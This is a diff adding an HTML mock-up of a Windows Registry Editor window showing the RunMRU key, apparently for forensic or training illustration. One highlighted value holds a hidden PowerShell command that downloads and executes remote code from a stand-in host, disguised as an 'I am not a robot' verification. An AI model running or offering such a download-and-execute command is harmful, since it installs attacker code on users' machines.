@@ -1,0 +1,33 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><meta name="screen-width" content="900"><link rel="stylesheet" href="../base.css">
+<style>
+.win { width: 844px; }
+.regedit .panes { grid-template-columns: 200px 1fr; min-height: 200px; }
+.regedit td.data { white-space: normal; font-family: "DejaVu Sans Mono", monospace; font-size: 11.5px; word-break: break-all; }
+.regedit td.n { width: 90px; }
+.regedit td.t { width: 70px; }
+</style></head>
+<body><div id="screen" class="desktop">
+<div class="win regedit">
+  <div class="titlebar"><span class="title">Registry Editor</span><span class="controls"><span>&#8212;</span><span>&#9744;</span><span>&#10005;</span></span></div>
+  <div class="path">Computer\HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU</div>
+  <div class="panes">
+    <div class="tree">
+      <div>&#9662; Explorer</div>
+      <div style="padding-left:26px">&#9656; RecentDocs</div>
+      <div style="padding-left:26px" class="sel">RunMRU</div>
+      <div style="padding-left:26px">&#9656; Shell Folders</div>
+      <div style="padding-left:26px">TypedPaths</div>
+      <div style="padding-left:26px">&#9656; UserAssist</div>
+    </div>
+    <table>
+      <tr><th>Name</th><th>Type</th><th>Data</th></tr>
+      <tr><td class="n">(Default)</td><td class="t">REG_SZ</td><td class="data">(value not set)</td></tr>
+      <tr class="hl"><td class="n">a</td><td class="t">REG_SZ</td><td class="data">powershell -w h -c "iex(iwr https://check.example.com/v.txt -UseBasicParsing)" # I am not a robot - Verification ID 4721\1</td></tr>
+      <tr><td class="n">b</td><td class="t">REG_SZ</td><td class="data">notepad\1</td></tr>
+      <tr><td class="n">c</td><td class="t">REG_SZ</td><td class="data">cmd\1</td></tr>
+      <tr><td class="n">MRUList</td><td class="t">REG_SZ</td><td class="data">acb</td></tr>
+    </table>
+  </div>
+</div>
+</div></body></html>
